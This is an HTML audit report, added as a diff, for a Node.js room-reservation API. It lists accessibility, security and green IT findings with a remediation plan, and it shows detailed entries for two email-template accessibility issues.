@@ -1,0 +1,1223 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'">
+<title>Audit report — audit-02-api-node</title>
+<style>
+:root {
+    color-scheme: light dark;
+    --text: #14161c; --muted: #565b6b; --background: #f4f5f8; --surface: #ffffff; --sunken: #f0f1f5;
+    --border: #dcdfe7; --accent: #3b4cca; --accent-soft: #e8ebfd; --shadow: 0 1px 2px rgb(20 22 28 / 6%), 0 4px 16px rgb(20 22 28 / 5%);
+    --critical: #c8261b; --critical-text: #8c1d18; --critical-soft: #fde7e5;
+    --major: #c2590a; --major-text: #7a3b00; --major-soft: #fdecd8;
+    --minor: #8f7400; --minor-text: #5a4b00; --minor-soft: #f8efc4;
+    --ok-text: #14603a; --ok-soft: #e2f4e9;
+}
+@media (prefers-color-scheme: dark) {
+    :root {
+        --text: #eceef4; --muted: #a9aebd; --background: #0e1014; --surface: #181b22; --sunken: #10131a;
+        --border: #2c313d; --accent: #a5b4ff; --accent-soft: #232a52; --shadow: 0 1px 2px rgb(0 0 0 / 40%);
+        --critical: #ff6b5e; --critical-text: #ffb4ab; --critical-soft: #451613;
+        --major: #ff9d45; --major-text: #ffcf9e; --major-soft: #40250b;
+        --minor: #e3c64a; --minor-text: #f0df8a; --minor-soft: #383007;
+        --ok-text: #8fe0b0; --ok-soft: #12321f;
+    }
+}
+* { box-sizing: border-box; }
+html { scroll-behavior: smooth; scroll-padding-top: 5.5rem; }
+@media (prefers-reduced-motion: reduce) { html { scroll-behavior: auto; } }
+body {
+    margin: 0 auto; padding: 2.5rem 1.25rem 5rem; max-width: 68rem;
+    font: 1rem/1.6 system-ui, -apple-system, 'Segoe UI', sans-serif; color: var(--text); background: var(--background);
+}
+a { color: var(--accent); text-underline-offset: 0.15em; }
+:focus-visible { outline: 3px solid var(--accent); outline-offset: 2px; border-radius: 0.25rem; }
+.skip-link { position: absolute; left: -999rem; }
+.skip-link:focus { position: static; }
+.eyebrow { margin: 0; font-size: 0.8rem; font-weight: 700; letter-spacing: 0.08em; text-transform: uppercase; color: var(--accent); }
+h1 { font-size: clamp(1.9rem, 4vw, 2.6rem); line-height: 1.15; letter-spacing: -0.02em; margin: 0.25rem 0 0.4rem; overflow-wrap: anywhere; }
+h2 { font-size: 1.4rem; letter-spacing: -0.01em; margin: 3rem 0 1rem; }
+h3 { font-size: 1.05rem; margin: 0; }
+.lead { margin: 0 0 1rem; color: var(--muted); }
+.muted { color: var(--muted); }
+.chips { display: flex; flex-wrap: wrap; gap: 0.5rem; margin: 0; padding: 0; list-style: none; }
+.chip { padding: 0.2rem 0.7rem; border: 1px solid var(--border); border-radius: 2rem; background: var(--surface); font-size: 0.875rem; color: var(--muted); }
+.chip strong { color: var(--text); font-weight: 600; }
+code, pre { font: 0.875em/1.5 ui-monospace, 'SF Mono', Menlo, Consolas, monospace; }
+code { background: var(--sunken); padding: 0.12em 0.35em; border-radius: 0.3rem; overflow-wrap: anywhere; }
+pre { background: var(--sunken); border: 1px solid var(--border); padding: 0.75rem 0.9rem; border-radius: 0.5rem; overflow-x: auto; margin: 0.4rem 0; }
+pre code { background: none; padding: 0; overflow-wrap: normal; font-size: 1em; }
+.card { background: var(--surface); border: 1px solid var(--border); border-radius: 0.9rem; box-shadow: var(--shadow); }
+.tiles { display: grid; grid-template-columns: repeat(4, 1fr); gap: 0.9rem; margin: 2rem 0 0.9rem; padding: 0; list-style: none; }
+.tile { padding: 1rem 1.15rem; border-top: 4px solid var(--border); }
+.tile.critical { border-top-color: var(--critical); }
+.tile.major { border-top-color: var(--major); }
+.tile.minor { border-top-color: var(--minor); }
+.tile.total { border-top-color: var(--accent); }
+.tile-value { display: block; font-size: 2.3rem; font-weight: 700; line-height: 1.1; font-variant-numeric: tabular-nums; }
+.tile-label { color: var(--muted); font-size: 0.9rem; }
+.axes { display: grid; grid-template-columns: repeat(3, 1fr); gap: 0.9rem; margin: 0; padding: 0; list-style: none; }
+.axis-card { padding: 1rem 1.15rem; }
+.axis-card a { font-weight: 700; font-size: 1.05rem; }
+.axis-total { float: right; font-weight: 700; font-variant-numeric: tabular-nums; }
+.bar { display: flex; gap: 2px; height: 0.6rem; margin: 0.75rem 0 0.6rem; border-radius: 1rem; overflow: hidden; background: var(--sunken); }
+.bar span { min-width: 0.4rem; }
+.bar .critical { background: var(--critical); }
+.bar .major { background: var(--major); }
+.bar .minor { background: var(--minor); }
+.axis-detail { margin: 0; font-size: 0.875rem; color: var(--muted); }
+.summary { margin-top: 0.9rem; padding: 1.25rem 1.4rem; }
+.summary p { margin: 0 0 1rem; max-width: 75ch; }
+.summary h3 { margin-bottom: 0.75rem; }
+.summary .eyebrow { margin: 0 0 0.6rem; }
+.priorities { margin: 0; padding: 0; list-style: none; counter-reset: priority; }
+.priorities li { counter-increment: priority; position: relative; padding: 0.55rem 0 0.55rem 2.6rem; border-top: 1px solid var(--border); }
+.priorities li::before {
+    content: counter(priority); position: absolute; left: 0; top: 0.55rem; width: 1.7rem; height: 1.7rem; border-radius: 50%;
+    background: var(--accent-soft); color: var(--accent); font-weight: 700; font-size: 0.875rem; line-height: 1.7rem; text-align: center;
+}
+.filters {
+    position: sticky; top: 0.6rem; z-index: 1; display: flex; flex-wrap: wrap; gap: 0.5rem 1.5rem; padding: 0.6rem 0.9rem; margin: 0 0 1rem;
+}
+fieldset { display: flex; flex-wrap: wrap; align-items: center; gap: 0.4rem; border: 0; margin: 0; padding: 0; min-width: 0; }
+legend { float: left; padding: 0; margin-right: 0.5rem; font-size: 0.8rem; font-weight: 700; letter-spacing: 0.06em; text-transform: uppercase; color: var(--muted); }
+fieldset label {
+    display: inline-flex; align-items: center; gap: 0.4rem; padding: 0.25rem 0.75rem; border: 1px solid var(--border);
+    border-radius: 2rem; font-size: 0.9rem; cursor: pointer; user-select: none;
+}
+fieldset label:has(input:checked) { background: var(--accent-soft); border-color: var(--accent); }
+fieldset label:has(input:focus-visible) { outline: 3px solid var(--accent); outline-offset: 2px; }
+fieldset input { accent-color: var(--accent); margin: 0; }
+.table-card { overflow-x: auto; }
+table { border-collapse: collapse; width: 100%; }
+th, td { text-align: left; padding: 0.55rem 0.9rem; border-bottom: 1px solid var(--border); vertical-align: top; }
+thead th { font-size: 0.8rem; letter-spacing: 0.06em; text-transform: uppercase; color: var(--muted); background: var(--sunken); }
+tbody tr:last-child td { border-bottom: 0; }
+tbody tr:hover { background: var(--sunken); }
+td p { margin: 0; }
+caption { text-align: left; font-weight: 700; padding: 0.8rem 0.9rem; }
+.badge { display: inline-flex; align-items: center; gap: 0.35rem; padding: 0.1rem 0.6rem; border-radius: 2rem; font-size: 0.8rem; font-weight: 700; white-space: nowrap; }
+.badge::before { content: ''; width: 0.5rem; height: 0.5rem; border-radius: 50%; background: currentColor; }
+.badge.critical { color: var(--critical-text); background: var(--critical-soft); }
+.badge.major { color: var(--major-text); background: var(--major-soft); }
+.badge.minor { color: var(--minor-text); background: var(--minor-soft); }
+.badge.confirmed { color: var(--ok-text); background: var(--ok-soft); }
+.section-count { color: var(--muted); font-weight: 400; }
+.finding { margin: 0 0 1rem; border-left: 5px solid var(--border); overflow: hidden; }
+.finding[data-severity='critical'] { border-left-color: var(--critical); }
+.finding[data-severity='major'] { border-left-color: var(--major); }
+.finding[data-severity='minor'] { border-left-color: var(--minor); }
+.finding:target { outline: 3px solid var(--accent); outline-offset: 2px; }
+.finding-header { padding: 1rem 1.25rem 0.9rem; border-bottom: 1px solid var(--border); }
+.finding-tags { display: flex; flex-wrap: wrap; align-items: center; gap: 0.5rem; margin: 0 0 0.45rem; font-size: 0.875rem; }
+.finding-id { font: 700 0.875rem ui-monospace, 'SF Mono', Menlo, Consolas, monospace; color: var(--muted); }
+.finding h3 { font-size: 1.15rem; line-height: 1.35; }
+.finding dl { margin: 0; padding: 1rem 1.25rem; display: grid; grid-template-columns: 6.5rem 1fr; gap: 0.75rem 1rem; }
+.finding dt { font-size: 0.8rem; font-weight: 700; letter-spacing: 0.06em; text-transform: uppercase; color: var(--muted); padding-top: 0.15rem; }
+.finding dd { margin: 0; min-width: 0; }
+.finding dd p { margin: 0 0 0.4rem; max-width: 80ch; }
+.finding dd > :last-child { margin-bottom: 0; }
+.back { margin: 0; padding: 0 1.25rem 0.9rem; font-size: 0.875rem; }
+details { margin: 0.6rem 0; padding: 0.7rem 1rem; }
+summary { cursor: pointer; font-weight: 600; }
+details[open] summary { margin-bottom: 0.5rem; }
+@media (max-width: 46rem) {
+    .tiles { grid-template-columns: repeat(2, 1fr); }
+    .axes { grid-template-columns: 1fr; }
+    .filters { position: static; }
+    .finding dl { grid-template-columns: 1fr; gap: 0.15rem; }
+    .finding dd { margin-bottom: 0.6rem; }
+}
+@media print {
+    body { background: none; max-width: none; padding: 0; }
+    .filters, .back { display: none; }
+    .card { box-shadow: none; }
+    .finding { break-inside: avoid; }
+}
+body:has(#filter-axis-accessibility:not(:checked)) main [data-axis="accessibility"],
+body:has(#filter-axis-security:not(:checked)) main [data-axis="security"],
+body:has(#filter-axis-green-it:not(:checked)) main [data-axis="green-it"],
+body:has(#filter-severity-critical:not(:checked)) main [data-severity="critical"],
+body:has(#filter-severity-major:not(:checked)) main [data-severity="major"],
+body:has(#filter-severity-minor:not(:checked)) main [data-severity="minor"] { display: none; }
+</style>
+</head>
+<body>
+<a class="skip-link" href="#findings">Skip to the findings</a>
+<header>
+<p class="eyebrow">Audit report</p>
+<h1>audit-02-api-node</h1>
+<p class="lead">Automatic audit on three axes: accessibility, security, green IT.</p>
+<ul class="chips"><li class="chip">Commit <strong>1f7f724</strong></li><li class="chip"><strong>19</strong> files</li><li class="chip">Model <strong>claude-haiku-5-5</strong></li><li class="chip"><strong>2026-12-04 at 10:43 UTC</strong></li><li class="chip">Every finding reviewed by a verifier agent</li></ul>
+</header>
+<main>
+<ul class="tiles">
+<li class="tile card total"><span class="tile-value">68</span> <span class="tile-label">findings retained</span></li>
+<li class="tile card critical"><span class="tile-value">11</span> <span class="tile-label">critical</span></li>
+<li class="tile card major"><span class="tile-value">31</span> <span class="tile-label">major</span></li>
+<li class="tile card minor"><span class="tile-value">26</span> <span class="tile-label">minor</span></li>
+</ul>
+<ul class="axes">
+<li class="axis-card card"><span class="axis-total">7</span><a href="#axis-accessibility">Accessibility</a>
+<div class="bar" aria-hidden="true"><span class="major" style="flex-grow:5"></span><span class="minor" style="flex-grow:2"></span></div>
+<p class="axis-detail">0 critical · 5 major · 2 minor</p></li>
+<li class="axis-card card"><span class="axis-total">42</span><a href="#axis-security">Security</a>
+<div class="bar" aria-hidden="true"><span class="critical" style="flex-grow:11"></span><span class="major" style="flex-grow:19"></span><span class="minor" style="flex-grow:12"></span></div>
+<p class="axis-detail">11 critical · 19 major · 12 minor</p></li>
+<li class="axis-card card"><span class="axis-total">19</span><a href="#axis-green-it">Green IT</a>
+<div class="bar" aria-hidden="true"><span class="major" style="flex-grow:7"></span><span class="minor" style="flex-grow:12"></span></div>
+<p class="axis-detail">0 critical · 7 major · 12 minor</p></li>
+</ul>
+<section class="summary card" aria-labelledby="summary-title"><h2 id="summary-title" class="eyebrow">Summary</h2><p>The repository is in a critical state on security: 11 of its 42 security findings are critical, covering committed production secrets, an authentication bypass that skips JWT signature checks, SQL injection in two routes, OS command injection, and remote code execution through the cookie deserializer. The remaining security findings are mostly major, including vulnerable dependencies, unsalted MD5 password hashing, and missing rate limiting on login. Accessibility has 7 findings (5 major, 2 minor), all in the confirmation email template and fixable within that single file. Green IT has 19 findings (7 major), concentrated in the reminder job that scans the whole reservations table every 10 seconds, the unbounded export and room listing routes, and a Docker image that ships development tooling.</p><h3>Where to start</h3><ol class="priorities"><li>Remove the .env file from the repository and the Docker image, rotate the exposed JWT secret and SMTP password, and delete the hardcoded fallback credentials (SEC-01, SEC-12, SEC-10).</li><li>Verify JWT signatures and expiration in the authentication middleware, and refuse to start without JWT_SECRET (SEC-03, SEC-20, SEC-23).</li><li>Remove node-serialize from the preferences cookie handling and drop the package, since it is an unpatched code execution path (SEC-11, SEC-02).</li><li>Replace the string-concatenated SQL in the login route and the salle search with parameterized queries (SEC-04, SEC-08).</li><li>Remove the shell exec and the unchecked nom parameter from the export route, and stop serving the exports folder publicly (SEC-05, SEC-06, SEC-25, SEC-09).</li><li>Add ownership checks and an allow-list of updatable fields to the reservation routes (SEC-07, SEC-26, SEC-27).</li></ol></section>
+<h2 id="findings">Findings</h2>
+<div class="filters card">
+<fieldset><legend>Axes</legend><label><input type="checkbox" id="filter-axis-accessibility" checked> Accessibility</label><label><input type="checkbox" id="filter-axis-security" checked> Security</label><label><input type="checkbox" id="filter-axis-green-it" checked> Green IT</label></fieldset>
+<fieldset><legend>Severities</legend><label><input type="checkbox" id="filter-severity-critical" checked> Critical</label><label><input type="checkbox" id="filter-severity-major" checked> Major</label><label><input type="checkbox" id="filter-severity-minor" checked> Minor</label></fieldset>
+</div>
+<div class="table-card card"><table>
+<caption>List of findings</caption>
+<thead><tr><th scope="col">Id</th><th scope="col">Severity</th><th scope="col">Finding</th><th scope="col">Location</th></tr></thead>
+<tbody><tr data-axis="accessibility" data-severity="major"><td><a href="#A11Y-01">A11Y-01</a></td><td><span class="badge major">Major</span></td><td>Missing lang attribute on html element of confirmation email</td><td><code>src/templates/confirmation.html:2</code></td></tr><tr data-axis="accessibility" data-severity="major"><td><a href="#A11Y-02">A11Y-02</a></td><td><span class="badge major">Major</span></td><td>Logo image without alt attribute in confirmation email</td><td><code>src/templates/confirmation.html:10</code></td></tr><tr data-axis="accessibility" data-severity="major"><td><a href="#A11Y-03">A11Y-03</a></td><td><span class="badge major">Major</span></td><td>Reservation status conveyed only by an orange colour swatch</td><td><code>src/templates/confirmation.html:18</code></td></tr><tr data-axis="accessibility" data-severity="major"><td><a href="#A11Y-04">A11Y-04</a></td><td><span class="badge major">Major</span></td><td>Non-descriptive link text &quot;cliquez ici&quot; in confirmation email</td><td><code>src/templates/confirmation.html:21</code></td></tr><tr data-axis="accessibility" data-severity="major"><td><a href="#A11Y-05">A11Y-05</a></td><td><span class="badge major">Major</span></td><td>Footer text contrast 1.92:1 (#bbbbbb on #ffffff)</td><td><code>src/templates/confirmation.html:25</code></td></tr><tr data-axis="accessibility" data-severity="minor"><td><a href="#A11Y-06">A11Y-06</a></td><td><span class="badge minor">Minor</span></td><td>Missing title element in confirmation email</td><td><code>src/templates/confirmation.html:3</code></td></tr><tr data-axis="accessibility" data-severity="minor"><td><a href="#A11Y-07">A11Y-07</a></td><td><span class="badge minor">Minor</span></td><td>Reservation number not marked up as a heading</td><td><code>src/templates/confirmation.html:15</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-01">SEC-01</a></td><td><span class="badge critical">Critical</span></td><td>Production secrets committed in .env (JWT secret and SMTP password), not excluded by .gitignore</td><td><code>.env:3</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-02">SEC-02</a></td><td><span class="badge critical">Critical</span></td><td>node-serialize 0.0.4 is abandoned and has an unpatched code execution advisory</td><td><code>package.json:20</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-03">SEC-03</a></td><td><span class="badge critical">Critical</span></td><td>Authentication bypass: JWT is decoded but its signature is never verified</td><td><code>src/middleware/authentification.js:8</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-04">SEC-04</a></td><td><span class="badge critical">Critical</span></td><td>SQL injection in the login query built by string concatenation</td><td><code>src/routes/auth.js:29</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-05">SEC-05</a></td><td><span class="badge critical">Critical</span></td><td>OS command injection in the export archive route</td><td><code>src/routes/export.js:24</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-06">SEC-06</a></td><td><span class="badge critical">Critical</span></td><td>Path traversal allows reading arbitrary server files via export download</td><td><code>src/routes/export.js:32</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-07">SEC-07</a></td><td><span class="badge critical">Critical</span></td><td>Any authenticated user can modify any reservation, including status, price and owner (mass assignment)</td><td><code>src/routes/reservations.js:40</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-08">SEC-08</a></td><td><span class="badge critical">Critical</span></td><td>SQL injection in the public salle search endpoint</td><td><code>src/routes/salles.js:25</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-09">SEC-09</a></td><td><span class="badge critical">Critical</span></td><td>Export directory published without authentication, with directory listing</td><td><code>src/server.js:28</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-10">SEC-10</a></td><td><span class="badge critical">Critical</span></td><td>Hardcoded fallback SMTP password in source code</td><td><code>src/utils/mail.js:10</code></td></tr><tr data-axis="security" data-severity="critical"><td><a href="#SEC-11">SEC-11</a></td><td><span class="badge critical">Critical</span></td><td>Cookie deserialization with node-serialize allows remote code execution</td><td><code>src/utils/preferences.js:8</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-12">SEC-12</a></td><td><span class="badge major">Major</span></td><td>Docker image copies the .env file with the production secrets</td><td><code>Dockerfile:4</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-13">SEC-13</a></td><td><span class="badge major">Major</span></td><td>body-parser 1.18.2 has high-severity denial-of-service advisories</td><td><code>package.json:12</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-14">SEC-14</a></td><td><span class="badge major">Major</span></td><td>express 4.16.0 has high-severity advisories (open redirect, XSS in redirect, vulnerable body-parser)</td><td><code>package.json:15</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-15">SEC-15</a></td><td><span class="badge major">Major</span></td><td>lodash 4.17.11 has critical known vulnerabilities (command injection, prototype pollution)</td><td><code>package.json:17</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-16">SEC-16</a></td><td><span class="badge major">Major</span></td><td>moment 2.24.0 has high-severity path traversal and ReDoS advisories</td><td><code>package.json:18</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-17">SEC-17</a></td><td><span class="badge major">Major</span></td><td>nodemailer 6.4.2 has critical header and command injection advisories</td><td><code>package.json:21</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-18">SEC-18</a></td><td><span class="badge major">Major</span></td><td>request 2.88.0 is deprecated, has critical SSRF advisories and is not used</td><td><code>package.json:23</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-19">SEC-19</a></td><td><span class="badge major">Major</span></td><td>sqlite3 4.0.6 has high-severity advisories (vulnerable node-pre-gyp and request)</td><td><code>package.json:25</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-20">SEC-20</a></td><td><span class="badge major">Major</span></td><td>Hardcoded fallback JWT signing secret</td><td><code>src/routes/auth.js:8</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-21">SEC-21</a></td><td><span class="badge major">Major</span></td><td>Passwords hashed with unsalted MD5</td><td><code>src/routes/auth.js:11</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-22">SEC-22</a></td><td><span class="badge major">Major</span></td><td>No limit on login attempts (no brute-force protection)</td><td><code>src/routes/auth.js:27</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-23">SEC-23</a></td><td><span class="badge major">Major</span></td><td>JWT issued without expiration</td><td><code>src/routes/auth.js:38</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-24">SEC-24</a></td><td><span class="badge major">Major</span></td><td>Login response returns the full user row, including the password hash</td><td><code>src/routes/auth.js:39</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-25">SEC-25</a></td><td><span class="badge major">Major</span></td><td>Path traversal allows writing CSV files outside the export directory</td><td><code>src/routes/export.js:23</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-26">SEC-26</a></td><td><span class="badge major">Major</span></td><td>Reservation detail readable by any authenticated user (IDOR)</td><td><code>src/routes/reservations.js:12</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-27">SEC-27</a></td><td><span class="badge major">Major</span></td><td>Any authenticated user can delete any reservation (no ownership check)</td><td><code>src/routes/reservations.js:53</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-28">SEC-28</a></td><td><span class="badge major">Major</span></td><td>Unauthenticated listing of every salle with all reservations and their owners</td><td><code>src/routes/salles.js:14</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-29">SEC-29</a></td><td><span class="badge major">Major</span></td><td>Error handler returns stack traces and internal messages to the client</td><td><code>src/server.js:41</code></td></tr><tr data-axis="security" data-severity="major"><td><a href="#SEC-30">SEC-30</a></td><td><span class="badge major">Major</span></td><td>Plaintext password written to the application logs at registration</td><td><code>src/utils/mail.js:20</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-31">SEC-31</a></td><td><span class="badge minor">Minor</span></td><td>No lockfile: dependency versions are not pinned in the repository</td><td>Repository as a whole</td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-32">SEC-32</a></td><td><span class="badge minor">Minor</span></td><td>Unpinned base image (node:latest)</td><td><code>Dockerfile:1</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-33">SEC-33</a></td><td><span class="badge minor">Minor</span></td><td>Container runs as root with the nodemon development server</td><td><code>Dockerfile:8</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-34">SEC-34</a></td><td><span class="badge minor">Minor</span></td><td>cookie-parser 1.4.3 has a low-severity advisory via the cookie package</td><td><code>package.json:13</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-35">SEC-35</a></td><td><span class="badge minor">Minor</span></td><td>jsonwebtoken 8.5.0 has high-severity advisories (algorithm confusion, insecure default verify)</td><td><code>package.json:16</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-36">SEC-36</a></td><td><span class="badge minor">Minor</span></td><td>nodemon 2.0.2 (development tool) is in production dependencies with a moderate advisory</td><td><code>package.json:22</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-37">SEC-37</a></td><td><span class="badge minor">Minor</span></td><td>Login error messages reveal whether an e-mail account exists</td><td><code>src/routes/auth.js:34</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-38">SEC-38</a></td><td><span class="badge minor">Minor</span></td><td>Reservation duration check bypassed by reversed or invalid dates</td><td><code>src/routes/reservations.js:22</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-39">SEC-39</a></td><td><span class="badge minor">Minor</span></td><td>No security headers middleware (helmet) on the Express application</td><td><code>src/server.js:19</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-40">SEC-40</a></td><td><span class="badge minor">Minor</span></td><td>CORS allows every origin with credentials</td><td><code>src/server.js:21</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-41">SEC-41</a></td><td><span class="badge minor">Minor</span></td><td>JSON and form bodies accepted up to 50 MB</td><td><code>src/server.js:23</code></td></tr><tr data-axis="security" data-severity="minor"><td><a href="#SEC-42">SEC-42</a></td><td><span class="badge minor">Minor</span></td><td>SMTP connection does not require TLS</td><td><code>src/utils/mail.js:7</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-01">GREEN-01</a></td><td><span class="badge major">Major</span></td><td>Reminder job loads the whole reservations table on every run</td><td><code>src/jobs/rappels.js:7</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-02">GREEN-02</a></td><td><span class="badge major">Major</span></td><td>N+1 queries and per-row writes in the reminder job</td><td><code>src/jobs/rappels.js:10</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-03">GREEN-03</a></td><td><span class="badge major">Major</span></td><td>Reminder job polls every 10 seconds</td><td><code>src/jobs/rappels.js:23</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-04">GREEN-04</a></td><td><span class="badge major">Major</span></td><td>Archive export loads the whole reservations table into memory</td><td><code>src/routes/export.js:16</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-05">GREEN-05</a></td><td><span class="badge major">Major</span></td><td>Export download reads the whole file synchronously into memory</td><td><code>src/routes/export.js:33</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-06">GREEN-06</a></td><td><span class="badge major">Major</span></td><td>N+1 queries and unbounded load in GET /api/salles</td><td><code>src/routes/salles.js:14</code></td></tr><tr data-axis="green-it" data-severity="major"><td><a href="#GREEN-07">GREEN-07</a></td><td><span class="badge major">Major</span></td><td>No response compression middleware on the API</td><td><code>src/server.js:19</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-08">GREEN-08</a></td><td><span class="badge minor">Minor</span></td><td>Generated export files not excluded from version control</td><td><code>.gitignore:2</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-09">GREEN-09</a></td><td><span class="badge minor">Minor</span></td><td>No lockfile: dependency tree not reproducible and not cacheable</td><td>Repository as a whole</td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-10">GREEN-10</a></td><td><span class="badge minor">Minor</span></td><td>Unpinned full base image node:latest, single stage</td><td><code>Dockerfile:1</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-11">GREEN-11</a></td><td><span class="badge minor">Minor</span></td><td>COPY . . before npm install: cache invalidated and host artefacts copied into the image</td><td><code>Dockerfile:4</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-12">GREEN-12</a></td><td><span class="badge minor">Minor</span></td><td>Production container runs nodemon (file watcher) instead of node</td><td><code>Dockerfile:8</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-13">GREEN-13</a></td><td><span class="badge minor">Minor</span></td><td>lodash (full library) used for a single function call</td><td><code>package.json:17</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-14">GREEN-14</a></td><td><span class="badge minor">Minor</span></td><td>Development tool nodemon declared as a production dependency</td><td><code>package.json:22</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-15">GREEN-15</a></td><td><span class="badge minor">Minor</span></td><td>Declared dependency &quot;request&quot; is never imported</td><td><code>package.json:23</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-16">GREEN-16</a></td><td><span class="badge minor">Minor</span></td><td>Missing index on reservations.salle_id (and debut)</td><td><code>src/db.js:27</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-17">GREEN-17</a></td><td><span class="badge minor">Minor</span></td><td>CSV built by repeated string concatenation</td><td><code>src/routes/export.js:21</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-18">GREEN-18</a></td><td><span class="badge minor">Minor</span></td><td>Generated exports accumulate indefinitely and are written synchronously</td><td><code>src/routes/export.js:23</code></td></tr><tr data-axis="green-it" data-severity="minor"><td><a href="#GREEN-19">GREEN-19</a></td><td><span class="badge minor">Minor</span></td><td>Confirmation e-mail template read from disk on every send</td><td><code>src/utils/mail.js:26</code></td></tr></tbody>
+</table></div>
+<section data-axis="accessibility"><h2 id="axis-accessibility">Accessibility <span class="section-count">— 7 findings</span></h2>
+<article class="finding card" id="A11Y-01" data-axis="accessibility" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-01</span> <span class="badge major">Major</span> <code>src/templates/confirmation.html:2</code></p>
+<h3>Missing lang attribute on html element of confirmation email</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 8.3; WCAG 3.1.1</dd>
+<dt>Finding</dt><dd><p>The &lt;html&gt; element has no lang attribute, although all the content is in French. Screen readers cannot select the French voice and pronunciation rules, so the text may be read with the wrong language engine.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;html&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Declare the language on the root element: &lt;html lang=&quot;fr&quot;&gt;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 2 is a bare &lt;html&gt; tag with no lang attribute, while all content is French. This is a Level A failure (WCAG 3.1.1) that affects screen reader language selection.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-02" data-axis="accessibility" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-02</span> <span class="badge major">Major</span> <code>src/templates/confirmation.html:10</code></p>
+<h3>Logo image without alt attribute in confirmation email</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 1.1; WCAG 1.1.1</dd>
+<dt>Finding</dt><dd><p>The Mairie logo &lt;img&gt; has no alt attribute, so screen readers fall back on the file name or the URL and announce the organisation&#39;s identity poorly. The template is sent by src/utils/mail.js (confirmation()) for every new reservation. Mail clients that block remote images also show nothing in its place.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;img src=&quot;https://reservsalles.villebrune.example/img/logo-mairie.png&quot; width=&quot;180&quot;&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Add a meaningful alt text naming the organisation, for example: &lt;img src=&quot;https://reservsalles.villebrune.example/img/logo-mairie.png&quot; width=&quot;180&quot; alt=&quot;Mairie de Villebrune&quot;&gt;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 10 is an &lt;img&gt; with src and width but no alt attribute. mail.js line 27-29 sends this template unchanged as the HTML part for every confirmation, so the defect reaches users.</p></dd>
+</dl>
